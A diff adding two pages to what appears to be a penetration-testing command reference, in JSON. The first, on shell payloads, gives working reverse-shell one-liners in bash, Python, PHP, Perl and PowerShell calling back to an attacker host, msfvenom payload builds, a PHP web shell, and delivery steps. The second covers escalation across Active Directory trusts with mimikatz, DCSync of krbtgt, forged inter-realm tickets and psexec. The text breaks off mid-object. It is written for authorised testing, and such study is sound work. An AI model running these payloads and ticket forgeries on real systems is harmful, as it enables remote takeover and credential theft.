@@ -20406,6 +20406,433 @@
    "commandCount": 12
   },
   {
+   "slug": "shell-payloads",
+   "title": "Payloads & Web Shells — Bind, Reverse, msfvenom",
+   "navTitle": "",
+   "icon": "🧨",
+   "sector": "exploitation",
+   "group": "exploitation",
+   "groupLabel": "Exploitation & Payloads",
+   "kind": "workflow",
+   "order": 15,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "payloads"
+   ],
+   "description": "a shell is a payload plus a listener. The payload decides where the connection starts (bind or reverse) and what wraps it (raw shell, Meterpreter, web shell). Get the direction right for the target's firewall, choose the smallest format the host can execute, and catch it on a port you actually control. Stabilising the result and moving files are on the shells and file-transfer pages; this page is the payload side.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "shell-payloads-choose-and-build",
+     "title": "Choose and build",
+     "rawTitle": "Choose and build",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "shell-payloads-01",
+       "n": "01",
+       "title": "Decide bind or reverse",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "Reverse  target -> attacker    works through NAT and most egress rules\nBind     attacker -> target    needs an open inbound port on the target"
+        },
+        {
+         "lang": "bash",
+         "code": "nc -zv <TARGET_IP> <TARGET_PORT>\nnmap -sT -p <TARGET_PORT> <TARGET_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "whether the target can reach you at all. Reverse shells need outbound TCP from the target; bind shells need an inbound port the firewall already allows.",
+        "decision": "egress is open (the usual exam and lab case) → reverse payload. No egress but an allowed inbound port → bind payload. Neither → web shell or command execution inside an existing service.",
+        "next": "Step 02 or Step 03.",
+        "mistake": "choosing a bind shell on a host behind NAT. The port opens on the target and nobody can reach it.",
+        "evidence": "the egress test or the listening port, and the direction you chose."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "shell-payloads-02",
+       "n": "02",
+       "title": "Use a language one-liner when you have no payload",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# listener first, on Kali\nnc -lvnp <LOCAL_PORT>\n\n# then, on the target: pick the interpreter that exists\nbash -i >& /dev/tcp/<ATTACKER_IP>/<LOCAL_PORT> 0>&1\npython3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<ATTACKER_IP>\",<LOCAL_PORT>));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'\nphp -r '$s=fsockopen(\"<ATTACKER_IP>\",<LOCAL_PORT>);exec(\"/bin/sh -i <&3 >&3 2>&3\");'\nperl -e 'use Socket;$i=\"<ATTACKER_IP>\";$p=<LOCAL_PORT>;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));connect(S,sockaddr_in($p,inet_aton($i)));open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");'"
+        },
+        {
+         "lang": "powershell",
+         "code": "$c=New-Object Net.Sockets.TCPClient(\"<ATTACKER_IP>\",<LOCAL_PORT>);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([text.encoding]::ASCII).GetBytes($r+\"PS \"+(pwd).Path+\"> \");$s.Write($sb,0,$sb.Length);$s.Flush()};$c.Close()"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a prompt arriving on the listener. A one-liner needs no upload and no compiler, which is why it is the first thing to try.",
+        "decision": "a shell lands → stabilise it (shells page) and continue. Nothing arrives → the interpreter is missing or outbound is filtered; move to a compiled payload (Step 03).",
+        "next": "Step 03 if the one-liner fails, otherwise the shells page.",
+        "mistake": "assuming `bash` exists on the target. BusyBox, `sh` and PowerShell hosts need a different line.",
+        "evidence": "the interpreter used, the exact one-liner, and the listener output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "shell-payloads-03",
+       "n": "03",
+       "title": "Build a payload with msfvenom",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "msfvenom -l payloads | grep -E \"shell_reverse|meterpreter\" | head\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f elf -o <BINARY>\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o <BINARY>\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f exe -o <BINARY>\nmsfvenom -p php/reverse_php LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f raw -o <FILE>\nmsfvenom -p java/jsp_shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f war -o <FILE>\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ATTACKER_IP> LPORT=<LOCAL_PORT> -f elf -e x64/xor_dynamic -i 3 -o <BINARY>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a file with the right format for the target — `elf` for Linux, `exe` for Windows, `war` for Tomcat, `raw` PHP for a web root. `shell/reverse_tcp` is the staged form; `shell_reverse_tcp` is stageless and survives a listener that cannot serve a second stage.",
+        "decision": "the payload runs → Step 05. It is deleted or blocked → rebuild stageless, drop the encoder (it is not an AV bypass), or fall back to a one-liner.",
+        "next": "Step 05.",
+        "mistake": "matching the wrong architecture or using a staged payload behind a listener that only accepts one connection. `file <BINARY>` before you upload.",
+        "evidence": "the exact `msfvenom` command, the payload name, and the SHA-256 of the artefact."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "shell-payloads-04",
+       "n": "04",
+       "title": "Drop a web shell when you have file write",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ls /usr/share/webshells/php /usr/share/webshells/aspx\ncp /usr/share/laudanum/php/php-reverse-shell.php <FILE>\ncp /usr/share/webshells/aspx/cmdasp.aspx <FILE>"
+        },
+        {
+         "lang": "php",
+         "code": "<?php system($_GET[\"cmd\"]); ?>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a write primitive in a directory the web server executes, or an upload feature that lets you place the file. PHP, ASPX, JSP and CFM shells are in `/usr/share/webshells` and `/usr/share/laudanum`.",
+        "lookFor": "a request that returns command output, or a callback when you trigger the reverse shell. A web shell lives inside the web server's user, so its privilege is the service account.",
+        "decision": "command output returns → use it to fetch a full payload or read files. Uploaded but not executed → check the extension handler, the upload directory and the file permissions.",
+        "next": "Step 05 to catch a reverse shell, or the shells page to stabilise.",
+        "mistake": "uploading a `.php` shell to a server that only executes `.php5` or where uploads are stored outside the web root. Confirm the handler first.",
+        "evidence": "the shell path, the URL and parameter that trigger it, and the returned output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-catch-and-deliver",
+     "title": "Catch and deliver",
+     "rawTitle": "Catch and deliver",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "shell-payloads-05",
+       "n": "05",
+       "title": "Start the right listener",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nc -lvnp <LOCAL_PORT>\nrlwrap nc -lvnp <LOCAL_PORT>\nsocat TCP-LISTEN:<LOCAL_PORT>,reuseaddr,fork -"
+        },
+        {
+         "lang": "bash",
+         "code": "msfconsole -q -x \"use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\"\nmsfconsole -q -x \"use exploit/multi/handler; set PAYLOAD linux/x64/shell_reverse_tcp; set LHOST <ATTACKER_IP>; set LPORT <LOCAL_PORT>; run\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the connection arriving on the port you set in the payload, with the matching payload handler. A staged payload needs `multi/handler`, not plain `nc`.",
+        "decision": "a shell or Meterpreter session appears → Step 06. Nothing connects → the listener is on the wrong interface or port, or the payload's `LHOST` is wrong.",
+        "next": "Step 06.",
+        "mistake": "binding the listener to `127.0.0.1`. Use `-l` (all interfaces) or the VPN address, and open the port on the host firewall.",
+        "evidence": "the listener command, its bind address and port, and the session that arrived."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "shell-payloads-06",
+       "n": "06",
+       "title": "Deliver, trigger and confirm",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "file <BINARY>\nsha256sum <BINARY>\n# serve it, then trigger it once it is on the target\npython3 -m http.server <LOCAL_PORT>"
+        },
+        {
+         "lang": "text",
+         "code": "Windows:  C:\\Windows\\Temp\\<BINARY>.exe\nLinux:    /tmp/<BINARY> && chmod +x /tmp/<BINARY>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the file executing and the callback arriving, and a `whoami`/`hostname` that proves which context you landed in. Confirm the hash on both sides before you run it.",
+        "decision": "the callback is the expected user → continue with enumeration. It is SYSTEM or root → record it and move to post-exploitation carefully. No callback → re-check the delivery path (file-transfer page) and the listener.",
+        "next": "the shells page for a TTY, then enumeration.",
+        "mistake": "running a payload from a directory the account cannot execute, or over a `noexec` mount. Prefer `C:\\Windows\\Temp`, `/tmp` and `/dev/shm`.",
+        "evidence": "the file hash, the delivery command, the execution command, and the identity of the shell."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "shell-payloads-07",
+       "n": "07",
+       "title": "Remove the artefacts and record the chain",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "# on the target\nrm -f <BINARY> <FILE>\n# on Kali: stop listeners and handlers\njobs -l\nkill %1 2>/dev/null"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "removed payloads and web shells, closed listeners, and a note of the payload, format, port and handler.",
+        "decision": "the engagement continues → keep the payload recipe, not the binary. Finished → remove web shells from the web root and close every handler.",
+        "next": "reporting.",
+        "mistake": "leaving a web shell in a client's web root. It is an unauthenticated backdoor and a finding in its own right.",
+        "evidence": "the cleanup commands, the payload recipe, and the hash of anything retained for the report."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "payloads",
+       "tags": [
+        "payloads"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Target can reach Kali",
+         "Reverse payload (Step 01)",
+         "Open a bind port"
+        ],
+        [
+         "No egress, inbound port allowed",
+         "Bind payload (Step 01)",
+         "Retry the reverse shell"
+        ],
+        [
+         "Interpreter present",
+         "One-liner first (Step 02)",
+         "Upload a binary"
+        ],
+        [
+         "Need Meterpreter",
+         "Staged payload + `multi/handler` (Steps 03/05)",
+         "Catch it with `nc`"
+        ],
+        [
+         "Upload directory executes PHP",
+         "Web shell (Step 04)",
+         "Upload an `.exe` there"
+        ],
+        [
+         "Payload blocked",
+         "Stageless rebuild (Step 03)",
+         "Add more encoders blindly"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Listener gets nothing",
+         "Wrong `LHOST`/`LPORT` in the payload",
+         "Rebuild with the VPN address"
+        ],
+        [
+         "Connection refused on listener",
+         "Port already in use",
+         "`ss -tulnp` and pick another"
+        ],
+        [
+         "Session dies immediately",
+         "Staged payload, wrong handler",
+         "Use `multi/handler` with the same payload"
+        ],
+        [
+         "Web shell shows source",
+         "PHP not executed",
+         "Check the handler and extension"
+        ],
+        [
+         "`Permission denied` on Linux",
+         "No execute bit or `noexec`",
+         "`chmod +x`, move to `/dev/shm`"
+        ],
+        [
+         "Payload deleted by AV",
+         "Signature match",
+         "Stageless rebuild, or a one-liner instead"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The payload type, format, `LHOST`/`LPORT`, and hash.",
+        "The listener command and the port it bound.",
+        "The delivery and execution commands, and where the file landed.",
+        "The identity of the resulting shell (`whoami`, `hostname`).",
+        "Cleanup commands and anything retained."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`msfvenom -h`, `msfvenom -l payloads`, `nc -h`, `socat -h`.",
+        "Metasploit payloads:",
+        "Reverse shell generator:",
+        "PayloadsAllTheThings:",
+        "Webshells:",
+        "Laudanum:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "shell-payloads-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault field notes and checked against the locally installed `msfvenom`, `msfconsole`, `nc`, `ncat`, `socat`, `rlwrap`, `python3`, `php` and `file`. The Windows PowerShell one-liner and the ASPX shell are target-side and were not executed here. No payload was delivered, so every step is **Documented**. Architectures, interpreters, upload paths and AV behaviour are environment dependent; Steps 04 and 06 are **Advanced** because they place and run code on the target."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 12
+  },
+  {
    "id": "4011e51238b581f6ac9af76979de40a7",
    "slug": "shells",
    "title": "Shells & File Transfer — Complete Command Reference",
@@ -26651,6 +27078,473 @@
    ],
    "stepCount": 7,
    "commandCount": 11
+  },
+  {
+   "slug": "ad-trusts",
+   "title": "AD Trusts — Child, Parent, Forest & Double Hop",
+   "navTitle": "",
+   "icon": "🌉",
+   "sector": "ad",
+   "group": "ad",
+   "groupLabel": "Active Directory",
+   "kind": "ad",
+   "order": 60,
+   "reviewed": "2026-12-06",
+   "tags": [
+    "trusts"
+   ],
+   "description": "a domain trust is a Kerberos referral. If you control the child domain's `krbtgt`, you can mint an inter-realm ticket for the parent and add the parent's high-privilege SIDs to it. Whether that works depends on the trust direction, SID filtering and selective authentication — so map the trust before you forge anything. Cross-forest trusts block more than parent-child trusts; the double-hop problem is a separate limit that bites after you land.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "ad-trusts-map-the-trust",
+     "title": "Map the trust",
+     "rawTitle": "Map the trust",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ad-trusts-01",
+       "n": "01",
+       "title": "Enumerate domains, direction and attributes",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "nltest /domain_trusts /all_trusts /v\nGet-ADTrust -Filter * | Select-Object Name,Direction,ForestTransitive,SIDFilteringQuarantined,SelectiveAuthentication"
+        },
+        {
+         "lang": "bash",
+         "code": "impacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>\nldapsearch -x -H \"ldap://<DOMAIN_CONTROLLER_IP>\" -D \"<USERNAME>@<DOMAIN>\" -w '<PASSWORD>' \\\n  -b \"dc=<DOMAIN_PART1>,dc=<DOMAIN_PART2>\" \"(objectClass=trustedDomain)\" \\\n  trustPartner trustDirection trustAttributes"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the trusting and trusted domains, `Direction` (inbound, outbound or bidirectional), `ForestTransitive`, and whether SID filtering or selective authentication is set. `lookupsid` confirms which SIDs the target will reveal.",
+        "decision": "a parent-child trust with SID filtering off → Step 03. A forest trust with quarantine on → Step 06 before you spend time forging.",
+        "next": "Step 02.",
+        "mistake": "treating every trust as bidirectional. Direction decides which domain's key forges a ticket the other will accept.",
+        "evidence": "the trust list with direction and attributes, and the SIDs enumerated."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ad-trusts-02",
+       "n": "02",
+       "title": "Collect the trust key and both SIDs",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "mimikatz.exe \"privilege::debug\" \"lsadump::trust /patch\" \"exit\"\nmimikatz.exe \"lsadump::dcsync /domain:<DOMAIN> /user:krbtgt\" \"exit\""
+        },
+        {
+         "lang": "bash",
+         "code": "impacket-secretsdump -just-dc-user krbtgt \"<DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>\"\nimpacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP> | grep -E \"Domain SID|Enterprise|Domain Admins\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "domain admin (or equivalent) in the domain whose key you need. The trust key is the `krbtgt` hash of that domain.",
+        "lookFor": "an `[Out] <TRUST_DOMAIN>` block with the inter-realm key, the child domain SID, and the parent's `Enterprise Admins` RID (519). `secretsdump` gives the same key as the `krbtgt` NT hash.",
+        "decision": "the key and both SIDs are in hand → Step 03. Only the child SID → enumerate the parent over the trust (Step 01) and try again.",
+        "next": "Step 03.",
+        "mistake": "using a normal account's hash. The trust key comes from the domain's `krbtgt`, not from a user.",
+        "evidence": "the trust name, the key (stored per the engagement rules), and both SIDs."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-cross-the-boundary",
+     "title": "Cross the boundary",
+     "rawTitle": "Cross the boundary",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ad-trusts-03",
+       "n": "03",
+       "title": "Forge an inter-realm TGT with SID history",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "impacket-ticketer -nthash <TRUST_KEY> -domain <DOMAIN> -domain-sid <DOMAIN_SID> \\\n  -extra-sid <EXTRA_SID> <USERNAME>\nexport KRB5CCNAME=\"$PWD/<USERNAME>.ccache\"\nklist"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `.ccache` whose ticket is for the target domain and carries the extra SID. `klist` shows the principal and the realm.",
+        "decision": "the ticket is issued locally → Step 04. `KDC_ERR_S_PRINCIPAL_UNKNOWN` or access denied → the SID filtering check in Step 06 applies.",
+        "next": "Step 04.",
+        "mistake": "putting the parent's key in `-nthash` with the child's `-domain`. The key, domain and SID must describe the same side of the trust.",
+        "evidence": "the `ticketer` command, the SIDs used, and the resulting cache."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ad-trusts-04",
+       "n": "04",
+       "title": "Use the ticket against the parent",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "impacket-secretsdump -k -no-pass -just-dc \"<TRUST_DOMAIN>/administrator@<DC_HOSTNAME>.<TRUST_DOMAIN>\"\nimpacket-psexec -k -no-pass \"<TRUST_DOMAIN>/administrator@<DC_HOSTNAME>.<TRUST_DOMAIN>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the parent DC's `krbtgt` hash or a SYSTEM shell. The ticket, not a password, carries the access.",
+        "decision": "DCSync works → the trust is fully crossed; record the parent hash and stop. Access denied → the SID was filtered or the service principal is wrong; go to Step 06.",
+        "next": "Step 08.",
+        "mistake": "using an IP address. Kerberos tickets are issued for hostnames, so the target must be addressed by FQDN with working DNS.",
+        "evidence": "the command, the parent accounts dumped, and the identity used."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ad-trusts-05",
+       "n": "05",
+       "title": "Windows route: golden ticket and `raiseChild`",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "mimikatz.exe \"kerberos::golden /user:fake /domain:<DOMAIN> /sid:<DOMAIN_SID> /sids:<EXTRA_SID> /rc4:<TRUST_KEY> /ptt\" \"exit\"\nklist\ndir \\\\<DC_HOSTNAME>.<TRUST_DOMAIN>\\c$"
+        },
+        {
+         "lang": "bash",
+         "code": "impacket-raiseChild -target-exec <DC_HOSTNAME>.<TRUST_DOMAIN> <DOMAIN>/<USERNAME>:<PASSWORD>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "an injected ticket in `klist` and the parent DC's administrative share opening, or `raiseChild` walking the trust and dumping the parent automatically.",
+        "decision": "the share opens → Step 08. `raiseChild` fails at a step → read which lookup or ticket request failed; it is usually SID filtering or a missing trust key.",
+        "next": "Step 08.",
+        "mistake": "injecting the forged ticket into a session that already holds a valid parent TGT. Purge first, or use a sacrificial logon session.",
+        "evidence": "the forged ticket parameters (without the key), `klist`, and the resource reached."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-limits-and-follow-through",
+     "title": "Limits and follow-through",
+     "rawTitle": "Limits and follow-through",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "ad-trusts-06",
+       "n": "06",
+       "title": "Check what the trust actually lets through",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nxc smb <DC_HOSTNAME>.<TRUST_DOMAIN> -u <USERNAME> -p '<PASSWORD>' --shares\nnxc ldap <DOMAIN_CONTROLLER_IP> -u <USERNAME> -p '<PASSWORD>' --query \"(objectClass=trustedDomain)\" \"*\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`SIDFilteringQuarantined: True` (the default for forest trusts) means `-extra-sid` is stripped. `SelectiveAuthentication` means the account needs \"Allowed to authenticate\" on the resource. Parent-child trusts usually leave filtering off for the child's own SIDs but still filter forest-external ones.",
+        "decision": "filtering is off → the forged ticket works. Filtering is on → only tickets for SIDs the trust accepts work; pivot to a resource in the trusting domain you already own instead.",
+        "next": "Step 07 or Step 08.",
+        "mistake": "assuming a forest trust behaves like a parent-child trust. SID filtering is exactly the difference.",
+        "evidence": "the trust attributes, the flag set, and the request that succeeded or failed."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ad-trusts-07",
+       "n": "07",
+       "title": "Work around the Kerberos double hop",
+       "priority": "Advanced",
+       "priorityRaw": "Advanced",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "Enter-PSSession -ComputerName <TARGET_HOST> -Credential (Get-Credential)\n# inside the session, this fails: the ticket cannot be delegated to a third host\nInvoke-Command -ComputerName <DC_HOSTNAME>.<TRUST_DOMAIN> -ScriptBlock { whoami }"
+        },
+        {
+         "lang": "bash",
+         "code": "nxc winrm <TARGET_HOST> -u <USERNAME> -p '<PASSWORD>' -x \"whoami\"\nimpacket-psexec \"<DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_HOST>\""
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "prereqs": "a session on host A and a need to reach host B from A. Without delegation, A cannot forward your ticket to B.",
+        "lookFor": "`Access is denied` or a logon failure on the second hop while the first hop works. Running the same command from Kali avoids the hop entirely.",
+        "decision": "the second hop fails → run the command from Kali against B, or use a host with unconstrained delegation. Delegation is configured → use it, and record that it was.",
+        "next": "Step 08.",
+        "mistake": "re-entering credentials inside the remote session and expecting a new ticket. `Enter-PSSession` does not create a delegatable one.",
+        "evidence": "the failing command, the error, the workaround used, and the successful second-hop output."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "ad-trusts-08",
+       "n": "08",
+       "title": "Prove the boundary and clean up",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "kdestroy -A 2>/dev/null\nrm -f <USERNAME>.ccache"
+        },
+        {
+         "lang": "text",
+         "code": "klist purge"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a short proof — the parent account dumped or the parent share listed — attached to the trust it came through. Then an empty cache and no forged tickets left behind.",
+        "decision": "the report needs the finding → state the trust, the key source, the SID injected and the access proved. Finished → purge every ticket and remove the cache.",
+        "next": "reporting.",
+        "mistake": "reporting \"Domain Admin\" without saying which domain. A child-to-parent escalation is a different finding from owning the forest root.",
+        "evidence": "the trust pair, the proof of access, the SIDs used, and the purge confirmation."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "trusts",
+       "tags": [
+        "trusts"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "Bidirectional parent-child trust",
+         "Forge with the child key (Step 03)",
+         "Use the parent's key"
+        ],
+        [
+         "Trust key unavailable",
+         "DCSync `krbtgt` first (Step 02)",
+         "Guess the key"
+        ],
+        [
+         "`SIDFilteringQuarantined: True`",
+         "Expect `-extra-sid` to be stripped (Step 06)",
+         "Retry the same ticket"
+        ],
+        [
+         "Selective authentication set",
+         "Use an allowed account (Step 06)",
+         "Forge a random user"
+        ],
+        [
+         "First hop works, second fails",
+         "Run from Kali (Step 07)",
+         "Re-enter credentials remotely"
+        ],
+        [
+         "Access proves out",
+         "Record the trust and the domain (Step 08)",
+         "Claim forest-wide admin"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`ticketer` output ignored",
+         "Wrong domain/SID pairing",
+         "Re-check both SIDs and the key source"
+        ],
+        [
+         "`KDC_ERR_S_PRINCIPAL_UNKNOWN`",
+         "IP instead of FQDN",
+         "Use the host's FQDN and DNS"
+        ],
+        [
+         "Access denied after injection",
+         "SID filtered",
+         "Check the trust attributes (Step 06)"
+        ],
+        [
+         "`raiseChild` fails midway",
+         "Missing rights or key",
+         "Read the failing step, dump `krbtgt` first"
+        ],
+        [
+         "Second hop denied",
+         "No delegation",
+         "Run from Kali or use a delegation host"
+        ],
+        [
+         "Ticket works, then stops",
+         "Expired or purged",
+         "Request a fresh one"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The trust list with direction, transitivity and filtering flags.",
+        "The key source (DCSync or `lsadump::trust`) and both SIDs.",
+        "The forged ticket parameters and the cache it produced.",
+        "The parent resource reached and the identity that reached it.",
+        "The double-hop workaround, if used, and the purge commands."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "ad-trusts-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
